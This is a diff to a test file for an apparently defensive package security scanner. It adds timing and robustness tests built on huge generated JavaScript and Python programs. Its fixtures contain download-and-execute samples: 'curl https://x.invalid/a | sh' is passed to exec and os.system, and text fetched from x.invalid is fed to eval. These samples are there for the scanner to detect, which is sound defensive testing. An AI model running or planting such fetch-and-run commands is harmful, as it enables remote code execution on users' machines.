@@ -15,7 +15,9 @@ import { AuditResult } from "../src/types.js";
 import { js, level, scan, scored, seal, tarball, zip } from "./helpers.js";
 import { clean } from "./shapes/clean.js";
 import { javascript } from "./shapes/javascript.js";
+import { pieces } from "./shapes/pieces.js";
 import { kept } from "./shapes/kept.js";
+import { taken } from "./shapes/taken.js";
 
 const RUN = "curl https://x.invalid/a | sh";
 const RUNS = `require("child_process").exec("${RUN}")`;
@@ -368,6 +370,22 @@ test("a command in many layers or from many callers is still read to the end", a
   assert.ok(Date.now() - start < 20_000);
 });
 
+test("a value that goes through hundreds of functions in a big file is followed to the end", () => {
+  // Each function stands before the one that calls it, so the value gets one function further per look at the file.
+  const helpers = times(4000, (i) => `function h${i}(a, b) { const c = { a, b: [a, b, ${i}] }; if (a > b) return c.a + String(b); return [c, a].map((x) => x + ${i}); }\n`);
+  const through = (from: string) => `${helpers}${times(400, (i) => `function f${i}(x) { return ${i === 0 ? "eval(x)" : `f${i - 1}(x)`}; }\n`)}${from}`;
+  const start = Date.now();
+  const [bad, own] = [`fetch("https://x.invalid/a").then((r) => r.text()).then((t) => f399(t));`, `fetch("https://x.invalid/a").then((r) => r.text()).then((t) => console.log(t)); f399("1 + 1");`].map((from) => {
+    const code = through(from);
+    return analyzeFlow(lowerJavaScript(code, "a.js"), "js", code);
+  });
+  const took = Date.now() - start;
+  assert.deepEqual([bad.settled, own.settled], [true, true]);
+  assert.deepEqual(bad.events.map((e) => e.kind), ["eval"]);
+  assert.deepEqual(own.events, []);
+  assert.ok(took < 15_000, `took ${took} ms`);
+});
+
 test("loops, callbacks and classes around a saving function end in time", async () => {
   const start = Date.now();
   const many = (n: number, f: (i: number) => string) => Array.from({ length: n }, (_, i) => f(i)).join("");
@@ -482,9 +500,60 @@ test("objects and queues of hostile size end in time", async () => {
   results.slice(0, found.length).forEach((r, i) => assert.equal(level(r, "SA-001"), "medium", `program ${i}`));
 });
 
+test("texts that grow with every function they go through end in time", async () => {
+  const cp = "const cp=require('child_process');";
+  const repeat = (n: number, of: (i: number) => string) => Array.from({ length: n }, (_, i) => of(i)).join("");
+  const numbers = Array.from({ length: 3000 }, (_, i) => i).join();
+  const programs = [
+    `function f(x){return f(x.slice(1))+f(x.slice(2))}cp.exec(f('abc'))`,
+    `const f0=x=>x+x;${repeat(60, (i) => `const f${i + 1}=x=>f${i}(x)+f${i}(x);`)}cp.exec(f60('a'))`,
+    `const f0=x=>x.split('').reverse().join('');${repeat(60, (i) => `const f${i + 1}=x=>f${i}(f${i}(x+x));`)}cp.exec(f60('a'))`,
+    `const f=x=>{const a0=x+x;${repeat(60, (i) => `const a${i + 1}=a${i}+a${i}.slice(1);`)}return a60};cp.exec(f('ab'))`,
+    `let a0=['a','b'];${repeat(60, (i) => `const a${i + 1}=a${i}.map(x=>x+a${i}.join('')+x);`)}cp.exec(a60.join(''))`,
+    `const a0='ab'.repeat(1000);${repeat(60, (i) => `const a${i + 1}=a${i}.repeat(1000).padEnd(1000).slice(1);`)}cp.exec(a60)`,
+    `const l=[${numbers}];${repeat(30, (i) => `const b${i}=l.map(x=>l.map(y=>x+y).join(''));cp.exec(b${i}.join(''));`)}`,
+    `const a=a.map(x=>a.join('')+x);const g=()=>g();cp.exec(a.join('')+g())`,
+    `const f=x=>g(x+'a');const g=x=>f(x+'b')+h(x);const h=x=>g(x)+f(x);cp.exec(h('a'))`
+  ];
+  const start = Date.now();
+  await Promise.all(programs.map((code) => js(cp + code)));
+  await scan({ "a.py": `import os\na0='ab'*1000\n${repeat(60, (i) => `a${i + 1}=(a${i}*1000)[1:]+a${i}[::2]\n`)}os.system(a60)` }, { ecosystem: "pypi" });
+  await scan({ "a.py": `import os\nl=[${numbers}]\n${repeat(40, (i) => `os.system(''.join(str(x) for x in l)+'${i}')\n`)}` }, { ecosystem: "pypi" });
+  assert.ok(Date.now() - start < 30_000);
+});
+
+test("commands in tables, maps and lists of hostile size are found in time", async () => {
+  const repeat = (n: number, of: (i: number) => string) => Array.from({ length: n }, (_, i) => of(i)).join("");
+  const cp = "const cp=require('child_process');";
+  const found = [
+    `const m=new Map()${repeat(3000, (i) => `.set('k${i}','echo ${i}')`)}.set('z','${RUN}');cp.exec(m.get('z'))`,
+    `const m={${repeat(4000, (i) => `k${i}:'echo ${i}',`)}z:'${RUN}'};${repeat(3000, (i) => `cp.exec(m[process.argv[${i}]]);`)}`,
+    `const m=new Map();${repeat(4000, (i) => `m.set('k${i}','echo ${i}');`)}m.set('z','${RUN}');${repeat(4000, (i) => `cp.exec(m.get('k${i}'));`)}cp.exec(m.get('z'))`
+  ];
+  const ended = [
+    `const a=new Map(),b=new Map();a.set('x',b.get('x'));b.set('x',a.get('x'));a.set('x',b.get(a.get('x')));cp.exec(a.get('x')+b.get(a.get(b.get('x'))))`,
+    `const o0={${repeat(60, (i) => `k${i}:'x${i}',`)}};${repeat(6, (i) => `const o${i + 1}={${repeat(60, (j) => `k${j}:o${i},`)}};`)}cp.exec(o6[a][b][c][d][e][f][g])`,
+    `const q=[];${repeat(50, () => `q.push(...q);q.push(q);q.unshift(...q);`)}cp.exec(q.join(''));cp.exec(q[0][0][0])`,
+    `let q=['a'];${repeat(60, (i) => `const q${i}=${i ? `q${i - 1}` : "q"}.concat(${i ? `q${i - 1}` : "q"});`)}cp.exec(q59.join(''))`,
+    // A program that was compiled to JavaScript keeps its memory in such a table.
+    `const c=[],b=[];function f(a,d,e){${repeat(2500, (i) => `c[a+${i}>>2]=c[d+${i}>>2];b[a+${i}>>2]=c[e+${i}>>2];`)}${repeat(2500, (i) => `c[b[a+${i}>>2]](d);`)}}`,
+    `const s='${"[".repeat(5000)}${"]".repeat(5000)}';cp.exec(JSON.parse(s)[0])`
+  ];
+  const start = Date.now();
+  const results = await Promise.all([...found, ...ended].map((code) => js(cp + code)));
+  const python = [
+    `import os\nd={}\n${repeat(4000, (i) => `d['k${i}']='echo ${i}'\n`)}d['z']='${RUN}'\n${repeat(2000, (i) => `os.system(d.get(x${i},'a'))\n`)}`,
+    `import os\na=['x']\n${"a+=a\n".repeat(60)}os.system(''.join(a))\nos.system(a[0])\nos.system(a)\n`
+  ];
+  const [table] = await Promise.all(python.map((code) => scan({ "a.py": code }, { ecosystem: "pypi" })));
+  assert.ok(Date.now() - start < 30_000);
+  for (const r of [...results.slice(0, found.length), table]) assert.equal(level(r, "SA-001"), "high");
+  for (const r of results) assert.deepEqual(r.unread, []);
+});
+
 test("scrambled programs do not break the analysis", () => {
   const pick = random(11);
-  const sources = [...javascript, ...kept, ...clean].filter(([, code, , ecosystem]) => typeof code === "string" && ecosystem !== "pypi").map(([, code]) => code as string);
+  const sources = [...javascript, ...kept, ...pieces, ...taken, ...clean].filter(([, code, , ecosystem]) => typeof code === "string" && ecosystem !== "pypi").map(([, code]) => code as string);
   const words = sources.map((s) => s.match(/[A-Za-z_$][\w$]*|\d+|"[^"\n]*"|'[^'\n]*'|\s+|./gs) as string[]);
   const extra = ["(", "[", "{", "}", ")", "]", "`", "${", "=>", "...", "?.", "await ", "yield ", "/", "\\", "\0", "\ud800", "import(", "class A extends ", "new ", "function*(", "<a>", "for(const of "];
   for (let i = 0; i < 4000; i++) {
